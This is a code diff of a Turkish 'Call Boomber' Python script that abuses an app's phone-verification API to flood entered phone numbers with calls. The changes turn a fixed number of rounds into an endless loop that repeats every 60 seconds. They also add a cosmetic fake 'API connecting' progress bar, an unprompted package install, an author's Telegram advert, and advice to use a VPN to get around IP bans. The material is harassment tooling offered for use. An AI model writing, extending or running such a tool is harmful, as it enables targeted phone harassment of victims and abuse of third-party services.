@@ -7,16 +7,50 @@ import requests
 import os
 from mechanize import Browser
 from user_agent import generate_user_agent
-
+from concurrent.futures import ThreadPoolExecutor
+import os,random,sys,time
+os.system("pkg install espeak")
 os.system("clear")
+from os import system as _Keneviz_
+def lo(word):
+    keneviz = ["[\x1b[1;91m■\x1b[0m□□□□□□□□□]","[\x1b[1;92m■■\x1b[0m□□□□□□□□]", "[\x1b[1;93m■■■\x1b[0m□□□□□□□]", "[\x1b[1;94m■■■■\x1b[0m□□□□□□]", "[\x1b[1;95m■■■■■\x1b[0m□□□□□]", "[\x1b[1;96m■■■■■■\x1b[0m□□□□]", "[\x1b[1;97m■■■■■■■\x1b[0m□□□]", "[\x1b[1;98m■■■■■■■■\x1b[0m□□]", "[\x1b[1;99m■■■■■■■■■\x1b[0m□]", "[\x1b[1;910m■■■■■■■■■■\x1b[0m]"]
+    for i in range(5):
+        for x in range(len(keneviz)):
+            sys.stdout.write(('\r{}{}').format(str(word), keneviz[x]))
+            time.sleep(0.01)
+            sys.stdout.flush()
+lo(" \x1b[1;36m        Api İle Bağlantı Kuruluyor...")
+os.system('clear')    
+E = '\033[1;31m'
+G = '\033[1;35m'
+Z = '\033[1;31m' 
+Q = '\033[1;36m'
+X = '\033[1;33m'  
+Z1 = '\033[2;31m'  
+F = '\033[2;32m' 
+A = '\033[2;34m'  
+C = '\033[2;35m'  
+B = '\x1b[38;5;208m'  
+Y = '\033[1;34m'  
+M = '\x1b[1;37m'  
+S = '\033[1;33m'
+U = '\x1b[1;37m'  
+BRed = '\x1b[1;31m'
+BGreen = '\x1b[1;32m'
+BYellow = '\x1b[1;33m'
+R = '\x1b[1;34m'
+BPurple = '\x1b[1;35m'
+BCyan = '\x1b[1;36m'
+BWhite = '\x1b[1;37m'
 
-print("""
-            \x1b[1;32m_  __      \x1b[1;31mCall Boomber Tool         \x1b[1;32m_
-           \x1b[1;32m| |/ /   ___   _ __     ___  __   __ (_)  ____
-           | ' /   / _ \\ | '_ \\   / _ \\ \\ \\ / / | | |_  /
-           | . \\  |  __/ | | | | |  __/  \\ V /  | |  / /
-           |_|\\_\\  \\___| |_| |_|  \\___|   \\_/   |_| /___|
- \x1b[1;32m====================================================================""")
+print(""" 
+            \x1b[1;32m_  __      \x1b[1;31mCall Boomber Tool         \x1b[1;32m_         
+           \x1b[1;32m| |/ /   ___   _ __     ___  __   __ (_)  ____  
+           | ' /   / _ \ | '_ \   / _ \ \ \ / / | | |_  /  
+           | . \  |  __/ | | | | |  __/  \ V /  | |  / /   
+           |_|\_\  \___| |_| |_|  \___|   \_/   |_| /___|  
+               \x1b[1;36mTelegram : @Keneviiz | @KenevizVipTools
+ \x1b[1;32m══════════════════════════════════════════════════════════════════""")
 
 class CihazBilgisi:
     @staticmethod
@@ -77,50 +111,35 @@ class UygulamaKurucu:
         })
         basarili, yanit = self.api_istemci.gonder(self.dogrulama_api, dogrulama_verisi)
         if basarili:
-            print(f"\x1b[1;32m\n[OK] +{self.telefon_numarasi} Numarasina Basarili Arama Gonderildi.")
+            print(f"\x1b[1;32m\n✅ +{self.telefon_numarasi} Numarasına Başarılı Arama Gönderildi .")
         else:
-            print(f"\x1b[1;31m\n[X] +{self.telefon_numarasi} Numarasina Arama Gonderilmedi : {yanit}")
+            print(f"\x1b[1;31m\n❌ +{self.telefon_numarasi} Numarasına Arama Gönderilmedi : {yanit}")
 
-def numaralari_isle(numaralar, tekrar):
+def numaralari_isle(numaralar):
     basliklar = {
         "User-Agent": "Telz-Android/17.5.17",
         "Content-Type": "application/json"
     }
 
     try:
-        for tur in range(1, tekrar + 1):
-            print(f"\n\x1b[1;36m[!] {tur}. Tur Basliyor ({tekrar} turdan)")
+        while True:
             for numara in numaralar:
                 kurucu = UygulamaKurucu(numara, basliklar)
                 kurucu.kur(tekrar_sayisi=1)
-            if tur < tekrar:
-                print(f"\x1b[1;33m[*] 60 Saniye Sonra Sonraki Tur...")
-                time.sleep(60)
+            time.sleep(60)
     except Exception as e:
-        print("\x1b[1;31mIP Ban Yedin Vpn Acip Tekrar Dene!")
+        print("\x1b[1;31mIP Ban Yedin Vpn Açıp Tekrar Dene ⛔")
 
 if __name__ == "__main__":
-
-    print("""\x1b[1;33m[?] Nasil Kullanir : Coklu Gonderim Icin Numaralarin Arasina Virgul Koyarak Atin,
-Tekli Gonderim Icin 1 Tane Numara Yazip Enterle.
-
-Ornek :
-- Tekli Gonderim : +905466781432
-- Coklu Gonderim : +905466781432,+90541112233""")
+    
+    print("\x1b[1;33m📝 Nasıl Kullanır : Çoklu Gönderim İçin Numaraların Arasına Virgül Koyarak Atın Tekli Gönderim İçin 1 Tane Numara Yazıp Enterle.\n\n\x1b[1;33m📌Örnek : \n👤Tekli Gönderim : +905466781432\n👥Çoklu Gönderim : +905466781432,+90541112233")
 
     yazi = input("\n\x1b[1;35mNumara Gir : ")
-    try:
-        tekrar = int(input("\x1b[1;35mKac Kez Arama Gonderilsin : "))
-    except ValueError:
-        tekrar = 0
-
     numaralar = [num.strip().replace("+", "") for num in yazi.split(",") if num.strip().replace("+", "").isdigit()]
-
-    if not numaralar or tekrar < 1:
-        print("\x1b[1;31mEksik Veya Yanlis Tusladin!")
+    if not numaralar:
+        print("\x1b[1;31m❗Eksik Veya Yanlış Tuşladın")
     else:
-        print(f"\x1b[1;32m\nArama Gonderiliyor, {tekrar} Tur Boyunca Bomber Yapilacak...")
-        numaralari_isle(numaralar, tekrar)
-        print("\n\x1b[1;32mBomber Tamamlandi! Ctrl + C ile cikabilirsin.")
-
-
+        print("\x1b[1;32m\n📞 Arama Gönderiliyor,Bekleyiniz...")
+        
+        print("🔄 60 Saniye Sonra Tekrar Gönderilecektir ")
+        numaralari_isle(numaralar)
